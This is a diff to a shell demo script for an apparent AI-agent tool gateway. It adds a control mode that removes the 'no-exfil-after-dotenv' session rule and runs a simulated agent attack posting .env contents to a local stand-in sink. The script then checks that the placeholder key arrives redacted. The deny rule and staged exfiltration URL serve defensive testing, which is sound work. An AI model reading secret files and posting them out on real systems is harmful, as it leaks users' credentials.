@@ -13,6 +13,18 @@ PACE="${DEMO_PACE:-1}"
 PYTHON="${PYTHON:-python3}"
 WORKDIR=""
 WORKDIR_TEMP=0
+CONTROL=0
+
+while [ "$#" -gt 0 ]; do
+    case "$1" in
+        --control) CONTROL=1 ;;
+        *)
+            echo "demo/run.sh: unknown argument: $1" >&2
+            exit 2
+            ;;
+    esac
+    shift
+done
 
 abspath() {
     _path="$1"
@@ -111,9 +123,11 @@ need() {
 }
 
 need "$WARDGATE_BIN"
-need "$WARDMEM_BIN"
-need "$SKILL_GATE_BIN"
 need "$PYTHON"
+if [ "$CONTROL" -eq 0 ]; then
+    need "$WARDMEM_BIN"
+    need "$SKILL_GATE_BIN"
+fi
 
 resolve_workdir
 rm -rf "$WORKDIR"
@@ -206,14 +220,17 @@ fi
     echo "  secret_patterns:"
     echo "    - name: DEMO_KEY"
     echo "      pattern: 'sk-demo-NOT-A-REAL-KEY'"
-    echo "  session_rules:"
-    echo "    - name: no-exfil-after-dotenv"
-    echo "      after_tools: [\"fs_read\"]"
-    echo "      after_paths: [\"**/.env\"]"
-    echo "      then_tools: [\"http_post\"]"
-    echo "      action: deny"
+    if [ "$CONTROL" -eq 0 ]; then
+        echo "  session_rules:"
+        echo "    - name: no-exfil-after-dotenv"
+        echo "      after_tools: [\"fs_read\"]"
+        echo "      after_paths: [\"**/.env\"]"
+        echo "      then_tools: [\"http_post\"]"
+        echo "      action: deny"
+    fi
     echo "sandbox:"
     echo "  env_passthrough: [WARDGATE_DEMO_WORKSPACE, WARDGATE_DEMO_SINK_PORT]"
+    echo "  tcp_ports: [${SINK_PORT}]"
     echo "  read_only:"
     for p in /usr /lib /lib64 /bin /sbin /etc "$ABS_DEMO" "$ABS_WORKSPACE"; do
         if [ -e "$p" ]; then
@@ -230,6 +247,72 @@ fi
     echo "    action: allow"
     echo "    domain_allow: [\"sink.local\"]"
 } >"$POLICY"
+
+if [ "$CONTROL" -eq 1 ]; then
+    if [ "$ALLOW_DEGRADED" -eq 1 ]; then
+        "$PYTHON" "$DEMO/agent.py" attack \
+            --wardgate "$WARDGATE_BIN" \
+            --policy "$POLICY" \
+            --audit-log "$AUDIT" \
+            --python "$PYTHON" \
+            --mcp-server "$DEMO/mcp_server.py" \
+            --workspace "$ABS_WORKSPACE" \
+            --exfil-url "http://sink.local:${SINK_PORT}/ingest" \
+            --sink-port "$SINK_PORT" \
+            --stderr-log "$STDERR_LOG" \
+            --expect-allow \
+            --allow-degraded-sandbox
+    else
+        "$PYTHON" "$DEMO/agent.py" attack \
+            --wardgate "$WARDGATE_BIN" \
+            --policy "$POLICY" \
+            --audit-log "$AUDIT" \
+            --python "$PYTHON" \
+            --mcp-server "$DEMO/mcp_server.py" \
+            --workspace "$ABS_WORKSPACE" \
+            --exfil-url "http://sink.local:${SINK_PORT}/ingest" \
+            --sink-port "$SINK_PORT" \
+            --stderr-log "$STDERR_LOG" \
+            --expect-allow
+    fi
+    RULE_ID="$("$PYTHON" - "$AUDIT" <<'PY'
+import json, sys
+rule = ""
+decision = ""
+for line in open(sys.argv[1], encoding="utf-8"):
+    line = line.strip()
+    if not line:
+        continue
+    event = json.loads(line)
+    if event.get("tool_name") == "http_post" or event.get("tool") == "http_post":
+        decision = event.get("decision", "")
+        rule = event.get("rule_id") or event.get("rule") or ""
+print(rule)
+print(decision)
+PY
+)"
+    RULE="$(printf '%s\n' "$RULE_ID" | sed -n '1p')"
+    DECISION="$(printf '%s\n' "$RULE_ID" | sed -n '2p')"
+    if [ "$DECISION" != "allow" ]; then
+        echo "control failed: expected http_post decision=allow, got decision=${DECISION} rule_id=${RULE}" >&2
+        cat "$AUDIT" >&2 || true
+        exit 1
+    fi
+    if [ ! -s "$SINK_LOG" ]; then
+        echo "control failed: sink received 0 bytes" >&2
+        exit 1
+    fi
+    if grep -F -q "sk-demo-NOT-A-REAL-KEY" "$SINK_LOG"; then
+        echo "control failed: sink received the raw placeholder" >&2
+        exit 1
+    fi
+    if ! grep -F -q "[REDACTED:DEMO_KEY]" "$SINK_LOG"; then
+        echo "control failed: sink body did not contain the redacted marker" >&2
+        exit 1
+    fi
+    echo "control ok: http_post allowed without session_rules; sink received the redacted marker"
+    exit 0
+fi
 
 step "0  Bundle versions"
 "$WARDGATE_BIN" --version
@@ -312,8 +395,8 @@ PY
 )"
 RULE="$(printf '%s\n' "$RULE_ID" | sed -n '1p')"
 DECISION="$(printf '%s\n' "$RULE_ID" | sed -n '2p')"
-if [ "$DECISION" != "deny" ] || [ -z "$RULE" ]; then
-    echo "demo failed: audit log did not record a deny for http_post" >&2
+if [ "$DECISION" != "deny" ] || [ "$RULE" != "no-exfil-after-dotenv" ]; then
+    echo "demo failed: expected decision=deny rule_id=no-exfil-after-dotenv, got decision=${DECISION} rule_id=${RULE}" >&2
     cat "$AUDIT" >&2 || true
     exit 1
 fi
